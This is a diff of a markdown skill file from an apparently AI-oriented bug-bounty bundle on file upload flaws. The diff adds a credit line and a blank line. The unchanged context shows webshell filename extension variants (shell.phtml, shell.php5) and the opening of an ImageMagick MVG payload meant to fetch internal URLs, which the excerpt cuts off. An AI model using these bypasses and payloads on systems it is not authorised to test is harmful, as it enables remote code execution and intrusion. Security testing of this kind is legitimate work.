@@ -4,6 +4,7 @@ description: "Hunt file upload bugs — RCE via webshell, XSS via SVG/HTML, SSRF
 sources: hackerone_public, cve_database, owasp, public_research
 report_count: 5
 ---
+> **Adaptation note:** this file ships in the Muse-BugHunter community adaptation of the upstream Claude-BugHunter bundle by Sachin Sharma — see [docs/credits.md](../../docs/credits.md) for full attribution.
 
 ## 9. FILE UPLOAD
 
@@ -53,6 +54,7 @@ filename=shell.phtml, shell.pHp, shell.php5   → extension variants
 ### ImageMagick SSRF / File Read (ImageTragick family + modern variants)
 ```bash
 # Upload this as a .mvg or rename to .jpg/.png (magic bytes bypass)
+
 # MVG SSRF payload — fetches internal URL during processing
 cat > /tmp/ssrf.mvg << 'EOF'
 push graphic-context
